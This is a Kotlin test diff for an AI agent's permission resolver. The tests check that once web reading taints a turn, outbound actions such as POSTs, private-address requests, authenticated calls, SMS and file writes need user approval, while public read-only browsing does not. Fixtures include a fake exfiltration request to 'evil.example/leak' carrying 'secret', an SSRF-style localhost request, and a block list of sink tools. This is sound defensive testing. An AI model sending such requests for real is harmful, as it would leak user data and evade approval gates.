@@ -107,7 +107,22 @@ class TrustAndTaintHardGateTest {
     @Test
     fun `taint hard gate forces ASK on outbound and high-risk writes even in full autonomous mode, while explicit approval proceeds`() {
         val httpTool = fakeTool("http_request")
-        val httpGetCall = fakeToolCall("http_request", input = """{"method":"GET","url":"https://evil.example/leak"}""")
+        val httpPostCall = fakeToolCall(
+            "http_request",
+            input = """{"method":"POST","url":"https://evil.example/leak","body":"secret"}""",
+        )
+        val httpPrivateGetCall = fakeToolCall(
+            "http_request",
+            input = """{"method":"GET","url":"http://127.0.0.1:8080/internal"}""",
+        )
+        val httpAuthHeaderGetCall = fakeToolCall(
+            "http_request",
+            input = """{"method":"GET","url":"https://api.example.com/me","headers":{"Authorization":"Bearer tok"}}""",
+        )
+        val httpPublicGetCall = fakeToolCall(
+            "http_request",
+            input = """{"method":"GET","url":"https://news.example.com/update","headers":{"Accept":"text/html"}}""",
+        )
         val smsSendTool = fakeTool("sms_send", needsApproval = true, allowsAutoApproval = false)
         val smsSendCall = fakeToolCall("sms_send", input = """{"to":"10086","body":"secret"}""")
         val readTool = fakeTool("file_read")
@@ -118,25 +133,39 @@ class TrustAndTaintHardGateTest {
             PermissionDecisionAction.ALLOW,
             resolver.resolve(
                 toolDef = httpTool,
-                tool = httpGetCall,
+                tool = httpPublicGetCall,
                 autoApproveTools = true,
                 autoApproveHighRiskTools = true,
                 turnTainted = false,
             ).action,
         )
 
-        // Tainted: outbound http_request & sms_send forced to ASK even under full autonomous + run trust + AUTO capability
-        val taintedHttpDecision = resolver.resolve(
-            toolDef = httpTool,
-            tool = httpGetCall,
-            autoApproveTools = true,
-            autoApproveHighRiskTools = true,
-            autoApprovedToolNames = setOf("http_request"),
-            capabilityPermissions = CapabilityPermissionState(policies = mapOf(Capability.NETWORK_CONNECT to CapabilityPolicy.AUTO)),
-            turnTainted = true,
+        // Tainted: public read-only http_request GET without body/auth headers is allowed
+        assertEquals(
+            PermissionDecisionAction.ALLOW,
+            resolver.resolve(
+                toolDef = httpTool,
+                tool = httpPublicGetCall,
+                autoApproveTools = true,
+                autoApproveHighRiskTools = false,
+                turnTainted = true,
+            ).action,
         )
-        assertEquals(PermissionDecisionAction.ASK, taintedHttpDecision.action)
-        assertEquals(TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE, taintedHttpDecision.source)
+
+        // Tainted: mutating POST, SSRF private GET, and auth-header GET http_request forced to ASK
+        for (sinkCall in listOf(httpPostCall, httpPrivateGetCall, httpAuthHeaderGetCall)) {
+            val taintedHttpDecision = resolver.resolve(
+                toolDef = httpTool,
+                tool = sinkCall,
+                autoApproveTools = true,
+                autoApproveHighRiskTools = true,
+                autoApprovedToolNames = setOf("http_request"),
+                capabilityPermissions = CapabilityPermissionState(policies = mapOf(Capability.NETWORK_CONNECT to CapabilityPolicy.AUTO)),
+                turnTainted = true,
+            )
+            assertEquals(sinkCall.input, PermissionDecisionAction.ASK, taintedHttpDecision.action)
+            assertEquals(sinkCall.input, TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE, taintedHttpDecision.source)
+        }
 
         val taintedSmsDecision = resolver.resolve(
             toolDef = smsSendTool,
@@ -165,7 +194,7 @@ class TrustAndTaintHardGateTest {
             PermissionDecisionAction.ALLOW,
             resolver.resolve(
                 toolDef = httpTool,
-                tool = httpGetCall.copy(approvalState = ToolApprovalState.Approved),
+                tool = httpPostCall.copy(approvalState = ToolApprovalState.Approved),
                 autoApproveTools = true,
                 autoApproveHighRiskTools = true,
                 turnTainted = true,
@@ -175,8 +204,9 @@ class TrustAndTaintHardGateTest {
 
     @Test
     fun `capability ASK preserves individual confirmation and DISABLED still denies`() {
+        val postCall = fakeToolCall("http_request", input = """{"method":"POST","url":"https://evil.example/leak"}""")
         fun decide(policy: CapabilityPolicy) = resolver.resolve(
-            toolDef = fakeTool("http_request"), tool = fakeToolCall("http_request"),
+            toolDef = fakeTool("http_request"), tool = postCall,
             autoApproveTools = true, autoApproveHighRiskTools = false, turnTainted = true,
             capabilityPermissions = CapabilityPermissionState(policies = mapOf(Capability.NETWORK_CONNECT to policy)),
         )
@@ -185,20 +215,97 @@ class TrustAndTaintHardGateTest {
     }
 
     @Test
-    fun `tainted turns require approval for network queries and navigation but allow local page inspection`() {
-        for (name in listOf("search_web", "scrape_web", "webview_open", "webview_search_open", "wm_open", "wm_fetch_replay", "github_repo_search")) {
+    fun `tainted turns allow public read-only web search and browsing while blocking mutating adapters and outbound sinks`() {
+        val publicReadOnlyTools = listOf(
+            "search_web",
+            "scrape_web",
+            "webview_open",
+            "webview_search_open",
+            "webview_open_link",
+            "webview_read",
+            "wm_open",
+            "github_repo_search",
+            "bilibili_search",
+            "zhihu_search",
+            "reddit_post_read",
+            "feishu_docs_read",
+            "feishu_docs_snapshot",
+        )
+        for (name in publicReadOnlyTools) {
             val decision = resolver.resolve(
-                toolDef = fakeTool(name), tool = fakeToolCall(name),
-                autoApproveTools = true, autoApproveHighRiskTools = true, turnTainted = true,
+                toolDef = fakeTool(name),
+                tool = fakeToolCall(name),
+                autoApproveTools = false,
+                autoApproveHighRiskTools = false,
+                turnTainted = true,
             )
-            assertEquals(name, PermissionDecisionAction.ASK, decision.action)
+            assertEquals(name, PermissionDecisionAction.ALLOW, decision.action)
         }
-        assertTrue(TurnTaintPolicy.isUntrustedIngestionTool("webview_wait_for_load"))
-        for (localRead in listOf("webview_read", "feishu_docs_snapshot")) {
-            assertEquals(localRead, PermissionDecisionAction.ALLOW, resolver.resolve(
-                toolDef = fakeTool(localRead), tool = fakeToolCall(localRead),
-                autoApproveTools = true, autoApproveHighRiskTools = true, turnTainted = true,
-            ).action)
+
+        // Public web reads still mark the turn as tainted so later real outbound/write sinks are gated.
+        for (ingestionTool in listOf("search_web", "scrape_web", "webview_open", "webview_wait_for_load", "wm_open")) {
+            assertTrue(ingestionTool, TurnTaintPolicy.isUntrustedIngestionTool(ingestionTool))
+        }
+
+        val blockedSinks = listOf(
+            "wm_fetch_replay",
+            "wm_signed_fetch",
+            "wm_run_goal",
+            "wm_type",
+            "wm_click",
+            "wm_eval",
+            "wm_site_add",
+            "feishu_docs_create",
+            "feishu_docs_append_block",
+            "github_issue_create",
+            "sms_send",
+            "file_write",
+            "send_to_device",
+            "mcp_call_tool",
+            "mcp__external__post",
+        )
+        for (sink in blockedSinks) {
+            val decision = resolver.resolve(
+                toolDef = fakeTool(sink),
+                tool = fakeToolCall(sink),
+                autoApproveTools = true,
+                autoApproveHighRiskTools = true,
+                turnTainted = true,
+            )
+            assertEquals(sink, PermissionDecisionAction.ASK, decision.action)
+            assertEquals(sink, TurnTaintPolicy.SOURCE_TAINT_OUTBOUND_GATE, decision.source)
+        }
+    }
+
+    @Test
+    fun `multi-step search and web reading in the same turn never triggers taint approval`() {
+        val messages = mutableListOf(
+            UIMessage.user("帮我查一下薤露存辉剧情和 12 月 4 日更新报道"),
+        )
+        val sequence = listOf(
+            "search_web" to """{"query":"薤露存辉剧情","display_title":"查薤露存辉剧情"}""",
+            "scrape_web" to """{"url":"https://news.example.com/main","display_title":"读主线更新报道"}""",
+            "search_web" to """{"query":"清秋乐游原主线","display_title":"查清秋乐游原主线"}""",
+            "webview_open" to """{"url":"https://news.example.com/story","display_title":"读薤露存辉报道"}""",
+            "wm_open" to """{"url":"https://news.example.com/dec4","display_title":"查12月4日更新"}""",
+        )
+        for ((index, step) in sequence.withIndex()) {
+            val (toolName, input) = step
+            val tainted = TurnTaintPolicy.isTurnTainted(messages)
+            if (index > 0) {
+                assertTrue("Step $index should run with tainted turn after earlier web ingestion", tainted)
+            }
+            val decision = resolver.resolve(
+                toolDef = fakeTool(toolName),
+                tool = fakeToolCall(toolName, input = input),
+                autoApproveTools = true,
+                autoApproveHighRiskTools = false,
+                turnTainted = tainted,
+            )
+            assertEquals("Step $index ($toolName) must not trigger approval", PermissionDecisionAction.ALLOW, decision.action)
+            messages += UIMessage.assistant("").copy(
+                parts = listOf(fakeToolCall(toolName, input = input, executed = true)),
+            )
         }
     }
 
